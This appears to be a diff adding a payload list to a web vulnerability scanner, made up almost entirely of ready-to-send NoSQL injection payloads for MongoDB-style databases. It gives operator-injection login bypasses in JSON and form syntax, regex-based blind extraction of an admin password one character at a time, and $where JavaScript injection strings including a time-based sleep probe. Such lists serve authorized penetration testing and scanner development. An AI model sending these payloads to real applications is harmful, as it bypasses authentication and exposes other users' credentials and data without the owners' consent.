@@ -1,0 +1,41 @@
+# NoSQL Injection Payloads (MongoDB / CouchDB etc.)
+# Native replacement for the abandoned Python-2 NoSQLMap. The scanner also probes
+# operator injection automatically via deep_nosqli_param() (--deep).
+# Sources (verified, maintained): PayloadsAllTheThings/NoSQL
+#   (https://swisskyrepo.github.io/PayloadsAllTheThings/NoSQL%20Injection) ·
+#   HackTricks NoSQL · PortSwigger NoSQL injection.
+
+# ── Auth bypass — JSON body (operator injection) ──────────────────────────────
+{"username": {"$ne": null}, "password": {"$ne": null}}
+{"username": {"$ne": ""}, "password": {"$ne": ""}}
+{"username": "admin", "password": {"$ne": "x"}}
+{"username": {"$gt": ""}, "password": {"$gt": ""}}
+{"username": {"$in": ["admin","administrator","root"]}, "password": {"$ne": "x"}}
+{"username": {"$regex": "^admin"}, "password": {"$ne": "x"}}
+
+# ── Auth bypass — URL / form (bracket operators) ──────────────────────────────
+username[$ne]=1&password[$ne]=1
+username[$ne]=&password[$ne]=
+username[$gt]=&password[$gt]=
+username[$regex]=^adm&password[$ne]=1
+user[$exists]=true&pass[$exists]=true
+
+# ── Blind extraction (regex, one char at a time) ──────────────────────────────
+{"username":"admin","password":{"$regex":"^a"}}
+{"username":"admin","password":{"$regex":"^a.*"}}
+username=admin&password[$regex]=^a.{0,20}$
+
+# ── $where / JavaScript injection (server-side JS eval) ───────────────────────
+{"$where": "sleep(5000)"}                      # time-based blind confirm
+{"$where": "this.password.match(/^a/)"}
+';return(true);var dummy='
+';return(this.password.length>0);var x='
+0;return true
+admin'||'1'=='1
+
+# ── Operator reference (inject these as values) ───────────────────────────────
+# $ne $eq $gt $gte $lt $lte $in $nin $regex $exists $where $or $and $not $expr
+# Send JSON with Content-Type: application/json, OR param[$op]=val in form/query.
+
+# Confirm: auth bypass must actually log you in / return another user's data;
+# a time-based $where sleep must reproduce (n≥10, Welch t>3). Not an error alone.
